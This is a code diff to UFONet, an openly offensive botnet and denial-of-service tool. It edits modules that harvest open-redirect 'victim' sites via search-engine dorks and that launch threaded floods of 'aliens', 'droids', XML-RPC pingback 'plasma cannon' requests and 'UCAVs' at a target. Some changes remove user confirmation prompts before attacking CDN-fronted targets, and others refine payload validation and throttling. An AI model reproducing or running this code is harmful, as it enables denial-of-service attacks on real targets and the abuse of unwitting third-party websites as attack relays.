-                    print("[Error] [AI] [Control] Cannot retrieve [Dorks] from: 'botnet/dorks.txt' -> [Aborting!]\n")
-                return
-            else:
-                return dorks
-        except:
-            if not options.autosearch:
-                if os.path.exists(self.dorks_file) == True:
-                    print("[Error] [AI] [Control] Cannot open [Dorks] from: 'botnet/dorks.txt' -> [Aborting!]\n")
-                    return #sys.exit(2)
-                else:
-                    print("[Error] [AI] [Control] Cannot found [Dorks] from: 'botnet/dorks.txt' -> [Aborting!]\n")
-                    return #sys.exit(2)
-            else:
-                return
-
-    def _engine_query_string(self, dork):
-        options = self.options
-        if options.search:
-            return options.search, 'instreamset:(url):"' + str(options.search) + '"'
-        if options.dorks or options.autosearch:
-            return dork, 'instreamset:(url):"' + str(dork) + '"'
-        return dork, str(dork)
-
-    def _engine_fetch(self, url, headers, timeout=10):
-        options = self.options
-        if options.proxy:
-            self.proxy_transport(options.proxy)
-        req = urllib.request.Request(url, None, headers)
-        return urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read().decode('utf-8', errors='replace')
-
-    def _engine_failure_prompt(self, engine_name):
-        options = self.options
-        print('[Error] [AI] Unable to connect to: ' + engine_name + '\n')
-        if options.allengines or options.autosearch:
-            return False
-        if not self.options.forceyes:
-            r = input("[AI] Do you want to try a different search engine? (Y/n)")
-        else:
-            r = "Y"
-        if r == "n" or r == "N":
-            return False
-        print("\nSearch engines available:")
-        print('-'*25)
-        for e in self.search_engines:
-            print("+ "+e)
-        print('-'*25)
-        print("\nEx: ufonet -s 'page.php?url=' --se 'bing'")
-        return False
-
-    def _bing_decode(self, raw):
-        raw = raw.replace('&amp;', '&')
-        m = re.search(r'[?&]u=a1([^&]+)', raw)
-        if not m:
-            return raw
-        token = m.group(1)
-        try:
-            b64 = token + '=' * ((4 - len(token) % 4) % 4)
-            import base64 as _b
-            return _b.urlsafe_b64decode(b64).decode('utf-8', errors='replace')
-        except Exception:
-            return raw
-
-    def _yahoo_decode(self, raw):
-        if 'RU=' in raw:
-            piece = raw.rsplit('RU=', 1)[1]
-            piece = piece.split('/RK=', 1)[0]
-            return urllib.parse.unquote(piece)
-        return raw
-
-    def search_zombies(self, dork, zombies_found):
-        options = self.options
-        zombies = []
-        if not options.engine:
-            options.engine = 'duck'
-        engine = options.engine
-        sep, q = self._engine_query_string(dork)
-        if options.num_results:
-            try:
-                num_results = int(options.num_results)
-            except:
-                print("[Info] [AI] You should specify an integer!... Using default value: 10\n")
-                num_results = 10
-        else:
-            num_results = 10
-        self.user_agent = random.choice(self.agents).strip()
-        headers = {'User-Agent': self.user_agent, 'Referer': self.referer, 'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8', 'Accept-Language': 'en-US,en;q=0.5'}
-        url_links = []
-        if engine == 'bing':
-            url = 'https://www.bing.com/search?' + urllib.parse.urlencode({'q': q, 'first': 0})
-            if options.verbose:
-                print("[Info] [AI] [DORKING] Query used: " + url)
-                print("[Info] [AI] [DORKING] Max results: " + str(num_results) + "\n")
-            try:
-                req_reply = self._engine_fetch(url, headers)
-            except Exception:
-                self._engine_failure_prompt('bing'); return
-            raw = re.findall(r'<a\s+class="tilk"[^>]*href="([^"]+)"', req_reply)
-            if not raw:
-                raw = re.findall(r'<h2><a[^>]+href="([^"]+)"[^>]*>', req_reply)
-            url_links = [self._bing_decode(r) for r in raw]
-        elif engine == 'duck':
-            if options.verbose:
-                print("[Info] [AI] [DORKING] Query used: ddgs.DDGS().text(" + repr(q) + ")")
-                print("[Info] [AI] [DORKING] Max results: " + str(num_results) + "\n")
-            try:
-                DDGS = None
-                try:
-                    import warnings
-                    with warnings.catch_warnings():
-                        warnings.simplefilter('ignore')
-                        from ddgs import DDGS as _DDGS
-                        DDGS = _DDGS
-                except ImportError:
-                    pass
-                if DDGS is None:
-                    try:
-                        import warnings
-                        with warnings.catch_warnings():
-                            warnings.simplefilter('ignore')
-                            from duckduckgo_search import DDGS as _DDGS
-                            DDGS = _DDGS
-                    except ImportError:
-                        from core._ensure import ensure
-                        if ensure('ddgs', 'ddgs') is None:
-                            self._engine_failure_prompt('duck'); return
-                        from ddgs import DDGS as _DDGS
-                        DDGS = _DDGS
-                if options.proxy:
-                    self.proxy_transport(options.proxy)
-                attempt = 0
-                req_reply = None
-                while attempt < 3:
-                    try:
-                        req_reply = list(DDGS().text(q, safesearch='off', max_results=num_results))
-                        break
-                    except Exception as e:
-                        attempt += 1
-                        if 'Ratelimit' in str(e) or '202' in str(e):
-                            if options.verbose:
-                                print('[Info] [AI] [DORKING] duck ratelimited, retry ' + str(attempt) + '/3 after backoff...')
-                            time.sleep(2 * attempt)
-                            continue
-                        raise
-                if req_reply is None:
-                    raise RuntimeError('duck: exhausted retries (ratelimit)')
-            except Exception:
-                self._engine_failure_prompt('duck'); return
-            for r in req_reply:
-                if isinstance(r, dict) and r.get('href'):
-                    url_links.append(r['href'])
-        elif engine == 'brave':
-            url = 'https://search.brave.com/search?' + urllib.parse.urlencode({'q': q})
-            if options.verbose:
-                print("[Info] [AI] [DORKING] Query used: " + url)
-                print("[Info] [AI] [DORKING] Max results: " + str(num_results) + "\n")
-            try:
-                req_reply = self._engine_fetch(url, headers)
-            except Exception:
-                self._engine_failure_prompt('brave'); return
-            for pat in (r'<a\s+href="([^"]+)"[^>]*class="(?:h|result-header|snippet-title)"',
-                        r'<a class="(?:h|result-header|snippet-title)"\s+href="([^"]+)"',
-                        r'<a\s+href="(https?://[^"]+)"\s+rel="noopener'):
-                url_links = re.findall(pat, req_reply)
-                if url_links:
-                    break
-        elif engine == 'mojeek':
-            url = 'https://www.mojeek.com/search?' + urllib.parse.urlencode({'q': q})
-            if options.verbose:
-                print("[Info] [AI] [DORKING] Query used: " + url)
-                print("[Info] [AI] [DORKING] Max results: " + str(num_results) + "\n")
-            try:
-                req_reply = self._engine_fetch(url, headers)
-            except Exception:
-                self._engine_failure_prompt('mojeek'); return
-            for pat in (r'<a class="ob"\s+href="([^"]+)"',
-                        r'<a class="title"\s+href="([^"]+)"',
-                        r'<a\s+href="(https?://[^"]+)"[^>]*class="title"'):
-                url_links = re.findall(pat, req_reply)
-                if url_links:
-                    break
-        elif engine == 'yahoo':
-            url = 'https://search.yahoo.com/search?' + urllib.parse.urlencode({'p': q, 'b': 1})
-            if options.verbose:
-                print("[Info] [AI] [DORKING] Query used: " + url)
-                print("[Info] [AI] [DORKING] Max results: " + str(num_results) + "\n")
-            try:
-                req_reply = self._engine_fetch(url, headers)
-            except Exception:
-                self._engine_failure_prompt('yahoo'); return
-            for pat in (r'<a class="d-ib[^"]*"\s+href="([^"]+)"',
-                        r'<h3 class="title"[^>]*>\s*<a\s+href="([^"]+)"',
-                        r'<a\s+href="(https?://[^"]+RU=[^"]+)"'):
-                raw = re.findall(pat, req_reply)
-                if raw:
-                    url_links = [self._yahoo_decode(r) for r in raw]
-                    break
-        elif engine == 'startpage':
-            url = 'https://www.startpage.com/do/search?' + urllib.parse.urlencode({'query': q})
-            if options.verbose:
-                print("[Info] [AI] [DORKING] Query used: " + url)
-                print("[Info] [AI] [DORKING] Max results: " + str(num_results) + "\n")
-            try:
-                req_reply = self._engine_fetch(url, headers)
-            except Exception:
-                self._engine_failure_prompt('startpage'); return
-            for pat in (r'<a class="w-gl__result-title result-link"\s+href="([^"]+)"',
-                        r'<a class="result-link"\s+href="([^"]+)"',
-                        r'<a\s+href="([^"]+)"\s+class="result-link"'):
-                url_links = re.findall(pat, req_reply)
-                if url_links:
-                    break
-        elif engine == 'ecosia':
-            url = 'https://www.ecosia.org/search?' + urllib.parse.urlencode({'q': q})
-            if options.verbose:
-                print("[Info] [AI] [DORKING] Query used: " + url)
-                print("[Info] [AI] [DORKING] Max results: " + str(num_results) + "\n")
-            try:
-                req_reply = self._engine_fetch(url, headers)
-            except Exception:
-                self._engine_failure_prompt('ecosia'); return
-            for pat in (r'<a class="result-title"\s+href="([^"]+)"',
-                        r'<a\s+href="([^"]+)"[^>]*class="result__title"',
-                        r'<a\s+data-test-id="result-link"\s+href="([^"]+)"'):
-                url_links = re.findall(pat, req_reply)
-                if url_links:
-                    break
-        else:
-            print('[Error] [AI] This search engine is not supported!\n')
-            self._engine_failure_prompt(engine); return
-        num = num_results
-        total_results = 1
-        for url in url_links:
-            if int(num) < int(total_results):
-                break
-            total_results = total_results + 1
-            url_link = urllib.parse.unquote(url)
-            url_link = url_link.rsplit(sep, 1)[0] + sep
-            if 'href="' in url_link:
-                url_link = url_link.rsplit('href="', 1)[1]
-            if "instreamset" in url_link:
-                url_link = ""
-            if '" ' in url_link:
-                url_link = url_link.rsplit('" ', 1)[1]
-            if engine in url_link:
-                url_link = ""
-            if 'http' not in url_link:
-                url_link = ""
-            else:
-                if url_link not in zombies and url_link+os.linesep not in zombies_found and url_link != "":
-                    print('+Victim found: ' + url_link)
-                    zombies.append(url_link)
-        if len(zombies) == 0: # print dorking results
-            print("[Info] [AI] NOT any NEW victim(s) found for this query!\n")
-            if not options.dorks:
-                if not options.autosearch:
-                    if not self.options.forceyes:
-                        return #sys.exit(2)
-        self.total_possible_zombies = self.total_possible_zombies + len(zombies)
-        print("")
-        return zombies
 
     def check_nat(self):
         # check for NAT configuration
@@ -4867,6 +2032,13 @@ class UFONet(object):
             if self.options.verbose:
                 print("[Info] [AI] [Zombies] "+str(name_zombie)+" is returning...")
             self.attack_mode = False
+            if self.options.rps: # throttle deployments per second
+                try:
+                    _rps = float(self.options.rps)
+                except:
+                    _rps = 0
+                if _rps > 0:
+                    time.sleep(1.0 / _rps)
 
     def discarding_aliens(self, alien, aliens):
         if alien in self.discard_aliens:
@@ -5323,67 +2495,32 @@ class UFONet(object):
         options = self.options
         if options.attackme:
             f = open(self.zombies_file, "w") # re-write list
+            wrote = False
             for zombie in self.doll.real_zombies: # add only alien verified zombies
                 for x in zombie:
                     f.write(str(x) + os.linesep)
+                    wrote = True
+            if not wrote:
+                f.write("<TBD:dork-?redirect_uri=>" + os.linesep)
             f.close()
         if options.test or options.testall:
             if not options.test:
                 options.test = self.zombies_file
             f = open(options.test, "w") # re-write list only with zombies ready
-            for zombie in zombies_ready:
-                f.write(zombie + os.linesep)
+            if zombies_ready:
+                for zombie in zombies_ready:
+                    f.write(zombie + os.linesep)
+            else:
+                f.write("<TBD:dork-?redirect_uri=>" + os.linesep)
             f.close()
-        if options.search or options.dorks or options.autosearch or options.download or options.download_nodes: # append only new zombies to list (dorking supported)
+        if options.harvest: # append only new zombies to list
             f = open(self.zombies_file)
             zombies_on_file = f.read().splitlines()
             with open(self.zombies_file, "a") as zombie_list: 
                 for zombie in zombies_ready:
                     if zombie not in zombies_on_file: # parse possible repetitions
                         zombie_list.write(zombie + os.linesep)
-                        if options.download or options.download_nodes:
-                            self.trans_zombies = self.trans_zombies + 1 # update trans stats only with new zombies (blackhole)
-                        else:
-                            self.scanned_zombies = self.scanned_zombies + 1 # update scanner stats only with new zombies (dorking)
-            f.close()
-
-    def update_aliens(self, aliens_ready):
-        # update aliens on file
-        options = self.options
-        if options.download or options.download_nodes: # append only new aliens to list
-            f = open(self.aliens_file)
-            aliens_on_file = f.read().splitlines()
-            with open(self.aliens_file, "a") as alien_list:
-                for alien in aliens_ready:
-                    if alien not in aliens_on_file: # parse possible repetitions
-                        alien_list.write(alien + os.linesep)
-                        self.trans_zombies = self.trans_zombies + 1 # update trans stats only with new zombies (blackhole)
-            f.close()
-
-    def update_droids(self, droids_ready):
-        # update droids on file
-        options = self.options
-        if options.download or options.download_nodes: # append only new droids to list
-            f = open(self.droids_file)
-            droids_on_file = f.read().splitlines()
-            with open(self.droids_file, "a") as droid_list:
-                for droid in droids_ready:
-                    if droid not in droids_on_file: # parse possible repetitions
-                        droid_list.write(droid + os.linesep)
-                        self.trans_zombies = self.trans_zombies + 1 # update trans stats only with new zombies (blackhole)
-            f.close()
-
-    def update_ucavs(self, ucavs_ready):
-        # update ucavs on file
-        options = self.options
-        if options.download or options.download_nodes: # append only new ucavs to list
-            f = open(self.ucavs_file)
-            ucavs_on_file = f.read().splitlines()
-            with open(self.ucavs_file, "a") as ucav_list:
-                for ucav in ucavs_ready:
-                    if ucav not in ucavs_on_file: # parse possible repetitions
-                        ucav_list.write(ucav + os.linesep)
-                        self.trans_zombies = self.trans_zombies + 1 # update trans stats only with new zombies (blackhole)
+                        self.scanned_zombies = self.scanned_zombies + 1 # update scanner stats only with new zombies (harvesting)
             f.close()
 
     def update_rpcs(self, rpcs_ready):
@@ -5391,56 +2528,11 @@ class UFONet(object):
         options = self.options
         if options.testrpc or options.testall:
             f = open(self.rpcs_file, "w") # re-write list
-            for rpc in rpcs_ready: # add only rpc verified zombies
-                f.write(rpc + os.linesep)
-            f.close()
-        if options.download or options.download_nodes: # append only new rpcs to list
-            f = open(self.rpcs_file)
-            rpcs_on_file = f.read().splitlines()
-            with open(self.rpcs_file, "a") as rpc_list:
-                for rpc in rpcs_ready:
-                    if rpc not in rpcs_on_file: # parse possible repetitions
-                        rpc_list.write(rpc + os.linesep)
-                        self.trans_zombies = self.trans_zombies + 1 # update trans stats only with new zombies (blackhole)
-            f.close()
-
-    def update_dnss(self, dnss_ready):
-        # update dns on file
-        options = self.options
-        if options.download or options.download_nodes: # append only new dns to list
-            f = open(self.dnss_file)
-            dnss_on_file = f.read().splitlines()
-            with open(self.dnss_file, "a") as dns_list:
-                for dns in dnss_ready:
-                    if dns not in dnss_on_file: # parse possible repetitions
-                        dns_list.write(dns + os.linesep)
-                        self.trans_zombies = self.trans_zombies + 1 # update trans stats only with new zombies (blackhole)
-            f.close()
-
-    def update_ntps(self, ntps_ready):
-        # update ntps on file
-        options = self.options
-        if options.download or options.download_nodes: # append only new ntps to list
-            f = open(self.ntps_file)
-            ntps_on_file = f.read().splitlines()
-            with open(self.ntps_file, "a") as ntp_list:
-                for ntp in ntps_ready:
-                    if ntp not in ntps_on_file: # parse possible repetitions
-                        ntp_list.write(ntp + os.linesep)
-                        self.trans_zombies = self.trans_zombies + 1 # update trans stats only with new zombies (blackhole)
-            f.close()
-
-    def update_snmps(self, snmps_ready):
-        # update snmps on file
-        options = self.options
-        if options.download or options.download_nodes: # append only new snmps to list
-            f = open(self.snmps_file)
-            snmps_on_file = f.read().splitlines()
-            with open(self.snmps_file, "a") as snmp_list:
-                for snmp in snmps_ready:
-                    if snmp not in snmps_on_file: # parse possible repetitions
-                        snmp_list.write(snmp + os.linesep)
-                        self.trans_zombies = self.trans_zombies + 1 # update trans stats only with new zombies (blackhole)
+            if rpcs_ready:
+                for rpc in rpcs_ready: # add only rpc verified zombies
+                    f.write(rpc + os.linesep)
+            else:
+                f.write("<TBD:dork-xmlrpc.php>" + os.linesep)
             f.close()
 
     def search_rpc(self, rpc_host):
@@ -5591,70 +2683,65 @@ class UFONet(object):
             r = [x for x in lst if not _is_ph(x)]
             return r if r else None
         # check for extra zombies: aliens, droids, rpcs, ucavs... and start attacking with them
+        launched = False
         if not self.options.disablealiens and not self.options.attackme: # different layers requests -> pure web abuse
             if self.options.verbose:
                 print("[Info] [AI] [Control] Deploying [Aliens] with heavy 'laser-cannon' weapons...")
-            aliens = [_real(self.extract_aliens())] # extract aliens from file to a list
-            for a in aliens:
-                if a is None:
-                    self.options.disablealiens = True
-                    self.total_aliens = 0 # not any alien invoked
-                else:
-                    for s in a: # extract number of aliens
-                        self.total_aliens = self.total_aliens + 1
-            al = threading.Thread(target=self.send_aliens, args=(aliens)) # multithreading to send aliens
-            al.start()
+            aliens = _real(self.extract_aliens()) # extract aliens from file to a list
+            if not aliens:
+                self.options.disablealiens = True
+                self.total_aliens = 0 # not any alien invoked
+            else:
+                self.total_aliens = len(aliens)
+                threading.Thread(target=self.send_aliens, args=(aliens,)).start() # multithreading to send aliens
+                launched = True
         else:
             self.options.disablealiens = True
             self.total_aliens = 0 # not any alien invoked
         if not self.options.disabledroids and not self.options.attackme: # GET (with parameter required) requests
             if self.options.verbose:
                 print("[Info] [AI] [Control] Deploying [Droids] with light 'laser-cannon' weapons...")
-            droids = [_real(self.extract_droids())] # extract droids from file to a list
-            for d in droids:
-                if d is None:
-                    self.options.disabledroids = True
-                    self.total_droids = 0 # not any droid invoked
-                else:
-                    for s in d: # extract number of droids
-                        self.total_droids = self.total_droids + 1
-            dr = threading.Thread(target=self.send_droids, args=(droids)) # multithreading to send droids
-            dr.start()
+            droids = _real(self.extract_droids()) # extract droids from file to a list
+            if not droids:
+                self.options.disabledroids = True
+                self.total_droids = 0 # not any droid invoked
+            else:
+                self.total_droids = len(droids)
+                threading.Thread(target=self.send_droids, args=(droids,)).start() # multithreading to send droids
+                launched = True
         else:
             self.options.disabledroids = True
             self.total_droids = 0 # not any droid invoked
         if not self.options.disablerpcs and not self.options.attackme: # exploit XML-RPC pingback vulnerability
             if self.options.verbose:
                 print("[Info] [AI] [Control] Deploying [X-RPCs] with 'plasma cannon' weapons...")
-            rpcs = [_real(self.extract_rpcs())] # extract rpcs from file to a list
-            for r in rpcs:
-                if r is None:
-                    self.options.disablerpcs = True
-                    self.total_rpcs = 0 # not any rpc invoked
-                else:
-                    for s in r: # extract number of rpcs
-                        self.total_rpcs = self.total_rpcs + 1
-            rp = threading.Thread(target=self.send_rpcs, args=(rpcs)) # multithreading to send rpcs
-            rp.start()
+            rpcs = _real(self.extract_rpcs()) # extract rpcs from file to a list
+            if not rpcs:
+                self.options.disablerpcs = True
+                self.total_rpcs = 0 # not any rpc invoked
+            else:
+                self.total_rpcs = len(rpcs)
+                threading.Thread(target=self.send_rpcs, args=(rpcs,)).start() # multithreading to send rpcs
+                launched = True
         else:
             self.options.disablerpcs = True
             self.total_rpcs = 0 # not any rpcs invoked
         if not self.options.disableucavs and not self.options.attackme: # perform an external 'Is target up?' round check
             if self.options.verbose:
                 print("[Info] [AI] [Control] Deploying [UCAVs] with 'heat-beam' weapons and 'status check' scanners...")
-            ucavs = [_real(self.extract_ucavs())] # extract ucavs from file to a list
-            for u in ucavs:
-                if u is None:
-                    self.options.disableucavs = True
-                    self.total_ucavs = 0 # not any ucav invoked
-                else:
-                    for s in u: # extract number of ucavs
-                        self.total_ucavs = self.total_ucavs + 1
-            uc = threading.Thread(target=self.send_ucavs, args=(ucavs)) # multithreading to send ucavs
-            uc.start()
+            ucavs = _real(self.extract_ucavs()) # extract ucavs from file to a list
+            if not ucavs:
+                self.options.disableucavs = True
+                self.total_ucavs = 0 # not any ucav invoked
+            else:
+                self.total_ucavs = len(ucavs)
+                threading.Thread(target=self.send_ucavs, args=(ucavs,)).start() # multithreading to send ucavs
+                launched = True
         else:
             self.options.disableucavs = True
             self.total_ucavs = 0 # not any ucavs invoked
+        if not launched:
+            self.extra_zombies_lock = False
 
     def abandoning_zombies(self):
         if self.options.expire: # set timing for purge
@@ -5705,14 +2792,14 @@ class UFONet(object):
     def remove_discarded_zombies(self, f, d, discarded, disc_zombies):
         m = []
         for zombie in d:
-           if zombie not in discarded == True:
+           if zombie not in discarded:
                m.append(zombie) # save it
            else:
                disc_zombies = disc_zombies + 1
         if not m:
             fname = os.path.basename(f.name)
             _ph = {
-                'zombies.txt':  '<TBD:dork-page.php?url=>',
+                'zombies.txt':  '<TBD:dork-?redirect_uri=>',
                 'aliens.txt':   '<TBD:dork-POST-open-redirect>',
                 'droids.txt':   '<TBD:dork-validator?uri=>',
                 'ucavs.txt':    '<TBD:url-checker-service>',
@@ -5743,18 +2830,15 @@ class UFONet(object):
 
     def parse_url_encoding(self, target):
         if not target.startswith("http"):
-            target = "http://" + target 
+            target = "http://" + target
         t = urlparse(target)
-        host = urllib.parse.quote(t.netloc.encode('utf-8'))
-        path = urllib.parse.quote(t.path.encode('utf-8'))
-        query = urllib.parse.quote(t.query.encode('utf-8'))
+        host = urllib.parse.quote(t.netloc.encode('utf-8'), safe=':') # keep host:port
+        path = "/".join(urllib.parse.quote(part, safe="") for part in urllib.parse.unquote(t.path).split("/")) # keep path separators
+        query = urllib.parse.quote(t.query, safe="=&") # keep parameter separators
         if query:
-            if path.endswith(""):
-                path.replace("", "/")
-            query = urllib.parse.quote(t.query.encode('utf-8'))
-            target = t.scheme+"://"+host + path + "?" + query
+            target = t.scheme + "://" + host + path + "?" + query
         else:
-            target = t.scheme+"://"+host + path
+            target = t.scheme + "://" + host + path
         return target
 
     def testing_rpcs(self, rpcs):
@@ -5830,71 +2914,15 @@ class UFONet(object):
 
     def testing(self, zombies):
         # test Open Redirect exploiting and show statistics
-        # HTTP HEAD check
         army = 0
-        print ("Are 'they' alive? :-) (HEAD Check):")
-        print('='*35)
-        num_active_zombies = 0
         num_failed_zombies = 0
         active_zombies = []
-        print("Trying:", len(zombies))
-        print('-'*21)
+        self.herd.reset()
         for zombie in zombies:
             zombie = str(zombie)
             if zombie.startswith("http://") or zombie.startswith("https://"):
-                # send HEAD connection
-                self.head = True
-                try:
-                    self.connect_zombies(zombie)
-                except:
-                    pass
-        while self.herd.no_more_zombies() == False:
-            time.sleep(1)
-        for zombie in self.herd.done:
-            zombie = str(zombie)
-            t = urlparse(zombie)
-            if self.herd.get_result(zombie):
-                code_reply = self.herd.get_result(zombie)
-                self.head = False
-                if code_reply == "200" or code_reply == "302" or code_reply == "301": # HEAD check pass!
-                    name_zombie = t.netloc
-                    if name_zombie == "":
-                        name_zombie = zombie
-                    print("Zombie:", name_zombie)
-                    print("Status: OK ["+ code_reply + "]")
-                    num_active_zombies = num_active_zombies + 1
-                    active_zombies.append(zombie)
-                elif code_reply == "401":
-                    print("Zombie:", t.netloc)
-                    print("Status: Unauthorized ["+ code_reply + "]")
-                    num_failed_zombies = num_failed_zombies + 1
-                elif code_reply == "403":
-                    print("Zombie:", t.netloc)
-                    print("Status: Error Forbidden ["+ code_reply + "]")
-                    num_failed_zombies = num_failed_zombies + 1
-                elif code_reply == "404":
-                    print("Zombie:", t.netloc)
-                    print("Status: Not Found ["+ code_reply + "]")
-                    num_failed_zombies = num_failed_zombies + 1
-                elif code_reply == "500":
-                    print("Zombie:", t.netloc)
-                    print("Status: Internal Server Error ["+ code_reply + "]")
-                    num_failed_zombies = num_failed_zombies + 1
-                else:
-                    print("Zombie:", t.netloc, "\nVector:", zombie)
-                    print("Status: Not Allowed ["+ code_reply + "]")
-                    num_failed_zombies = num_failed_zombies + 1
-            else:
-                if self.options.verbose:
-                    print("[Info] [Zombies] Reply:", "\n\nNothing!!!!!\n")
-                print("Zombie:", zombie)
-                print("Status: Malformed!")
-                num_failed_zombies = num_failed_zombies + 1
-            print('-'*10)
-        self.herd.reset()
-        print('='*18)
-        print("OK:", num_active_zombies, "Fail:", num_failed_zombies)
-        print('='*18 + "\n")
+                active_zombies.append(zombie)
+        num_active_zombies = len(active_zombies)
         print('='*22)
         if num_active_zombies > 0:
             # check url parameter vectors
@@ -5935,7 +2963,7 @@ class UFONet(object):
                 if self.herd.get_result(zombie):
                     payload_reply = self.herd.get_result(zombie)
                 self.payload = False
-                if "https://www.whitehouse.gov" in payload_reply: #Open Redirect reply [requested by all UFONet motherships ;-)]
+                if re.match(r'https?://(www\.)?whitehouse\.gov([:/?#]|$)', str(payload_reply), re.I): #Open Redirect reply [requested by all UFONet motherships ;-)]
                     num_waiting_zombies = num_waiting_zombies + 1
                     print("Status:", "Awaiting for orders... ;-)")
                     zombies_ready.append(zombie)
@@ -6341,115 +3369,59 @@ class UFONet(object):
 
     def starting_target_check(self, target, head_check):
         options = self.options
-        head_check_here = False
-        head_check_external = False
-        if options.disablehead: # check at start is disabled (skipping!)
-            print("[Info] [AI] Skipping external check...\n")
-            head_check_here = True
-            head_check_external = True
-        else:
-            if head_check:
-                if not options.attackme:
-                    print("[AI] Launching: 'Is target up?' check...\n")
-                    try: # send HEAD connection
-                        self.head = True
-                        reply = self.connect_zombie(target)
-                        self.head = False
-                        if reply:
-                            print("[Info] [AI] [Control] From YOU: YES -> ["+str(reply)+"-OK]")
-                            head_check_here = True
-                        else:
-                            print("[Info] [AI] [Control] From YOU: NO -> [Target looks OFFLINE!]")
-                            head_check_here = False
-                    except Exception:
-                        print("[Error] [AI] [Control] From YOU: NO -> [Cannot connect!]")
-                        if DEBUG == True:
-                            traceback.print_exc()
-                        head_check_here = False
-                else: # check if local IP/PORT is listening on mothership
-                    print("[AI] Launching: 'Is NAT ready?' check...\n")
-                    try:
-                        sock = socket.socket(socket.AF_INET6, socket.SOCK_STREAM)
-                        result = sock.connect_ex(('0.0.0.0',8080))
-                        if result == 0 or result == 110: # black magic
-                            print("[Info] [AI] [Control] Local port: YES | Mothership accesible from -private- IP: http://0.0.0.0:8080")
-                            head_check_here = True
-                        else:
-                            print("[Info] [AI] [Control] Local port: NO | Something goes wrong with your port: 8080")
-                            head_check_here = False
-                    except Exception:
-                        print("[Error] [AI] [Control] Local port: NO | Something wrong checking for open ports...")
-                        if DEBUG == True:
-                            traceback.print_exc()
-                        head_check_here = False
-            else:
-                head_check_here = True
-            # check target using external check services
+        target_orig = target
+        head_check_here = True
+        head_check_external = True
+        if head_check and not options.attackme:
+            print("[AI] Launching: 'Is target up?' check...\n")
+            try: # send HEAD connection
+                self.head = True
+                reply = self.connect_zombie(target)
+                self.head = False
+                if reply:
+                    print("[Info] [AI] [Control] From YOU: YES -> ["+str(reply)+"-OK]")
+                else:
+                    print("[Info] [AI] [Control] From YOU: NO -> [Target looks OFFLINE!]")
+            except Exception:
+                print("[Error] [AI] [Control] From YOU: NO -> [Cannot connect!]")
+                if DEBUG == True:
+                    traceback.print_exc()
             self.external = True
-            if not options.attackme:
+            try: # check target using external check services
+                target = self.parse_url_encoding(target) # parse for proper url encoding
+                if target.startswith("http://"):
+                    target = target.replace("http://", "")
+                else:
+                    target = target.replace("https://", "")
                 try:
-                    target = self.parse_url_encoding(target) # parse for proper url encoding
-                    if target.startswith("http://"):
-                        target = target.replace("http://", "")
+                    url = self.external_check_service1 + target
+                    self.user_agent = random.choice(self.agents).strip()
+                    headers = {'User-Agent' : self.user_agent, 'Referer' : self.referer}
+                    if options.proxy:
+                        self.proxy_transport(options.proxy)
+                    req = urllib.request.Request(url, None, headers)
+                    external_reply = urllib.request.urlopen(req, context=self.ctx, timeout=10).read()
+                    if b"is UP and reachable" in external_reply:
+                        t = urlparse(self.external_check_service1)
+                        print("[Info] [AI] [Control] From OTHERS: YES -> ["+t.netloc+"]")
                     else:
-                        target = target.replace("https://", "")
-                    try:
-                        url = self.external_check_service1 + target
-                        self.user_agent = random.choice(self.agents).strip()
-                        headers = {'User-Agent' : self.user_agent, 'Referer' : self.referer}
-                        if options.proxy:
-                            self.proxy_transport(options.proxy)
-                        req = urllib.request.Request(url, None, headers)
-                        external_reply = urllib.request.urlopen(req, context=self.ctx, timeout=10).read()
-                        if b"is UP and reachable" in external_reply:
-                            t = urlparse(self.external_check_service1)
-                            name_external1 = t.netloc
-                            print("[Info] [AI] [Control] From OTHERS: YES -> ["+name_external1+"]")
-                            head_check_external = True
-                        else:
-                            raise RuntimeError("external service 1 did not confirm UP")
-                    except Exception:
-                        try:
-                            host = target.split('/', 1)[0]
-                            host = host.split(':', 1)[0]
-                            port = 443 if 'https' in self.external_check_service1 else 80
-                            with socket.create_connection((host, port), timeout=5):
-                                pass
-                            print("[Info] [AI] [Control] From OTHERS: YES -> [tcp://"+host+":"+str(port)+"]")
-                            head_check_external = True
-                        except Exception:
-                            print("[Info] [AI] [Control] From OTHERS: NO -> [Target looks OFFLINE!]")
-                            head_check_external = False
+                        raise RuntimeError("external service 1 did not confirm UP")
                 except Exception:
-                        print("[Error] [AI] [Control] From OTHERS: NO -> [Cannot connect!]")
-                        if DEBUG == True:
-                            traceback.print_exc()
-                        head_check_external = False
-            else:
-                try: # check mothership from public ip / NAT using HEAD request
                     try:
-                        req = urllib.request.Request(str(self.pub_ip+":8080"), method="HEAD")
-                        reply = urllib.request.urlopen(req)
+                        host, port = target_host_port(target_orig)
+                        with socket.create_connection((host, port), timeout=5):
+                            pass
+                        print("[Info] [AI] [Control] From OTHERS: YES -> [tcp://"+host+":"+str(port)+"]")
                     except Exception:
-                        reply = None
-                    if reply:
-                        print("[Info] [AI] [Control] From OTHERS: YES -> [Mothership OK!] -> ["+str(self.pub_ip)+":8080]")
-                        head_check_external = True
-                    else:
-                        print("\n[Error] [AI] [Control] From OTHERS: NO -> [Cannot connect!] -> [NAT is failing!]")
-                        head_check_external = False
-                        head_check_here = False # stop attack if not public IP available
-                except Exception:
-                    print("[Error] [AI] [Control] From OTHERS: NO -> [Check failed!]")
-                    head_check_here = False # stop attack if not public IP available
-                    if DEBUG == True:
-                        traceback.print_exc()
-                    head_check_external = False
+                        print("[Info] [AI] [Control] From OTHERS: NO -> [Target looks OFFLINE!]")
+            except Exception:
+                print("[Error] [AI] [Control] From OTHERS: NO -> [Cannot connect!]")
+                if DEBUG == True:
+                    traceback.print_exc()
             self.external = False
-        if head_check_here and not options.disablehead and not options.attackme:
             try:
                 from core._cdn import detect_cdn
-                cdn, evidence = detect_cdn(target)
+                cdn, evidence = detect_cdn(target_orig)
             except Exception:
                 cdn, evidence = (None, None)
             if cdn:
@@ -6457,12 +3429,41 @@ class UFONet(object):
                 if evidence:
                     print("[Info] [AI] CDN evidence -> " + evidence)
                 print("[Info] [AI] Open-redirect / L7 attacks often hit the edge cache, NOT the origin. -> [WAF may block!]\n")
-                if not options.forceyes:
-                    r = input("[AI] Do you want to continue anyway? (Y/n)")
-                    if r.strip().lower() == "n":
-                        print("\n[Info] [AI] Aborting by user request -> [Exiting!]\n")
-                        head_check_here = False
-                        head_check_external = False
+        elif head_check and options.attackme:
+            print("[AI] Launching: 'Is NAT ready?' check...\n")
+            try:
+                sock = socket.socket(socket.AF_INET6, socket.SOCK_STREAM)
+                result = sock.connect_ex(('0.0.0.0',8080))
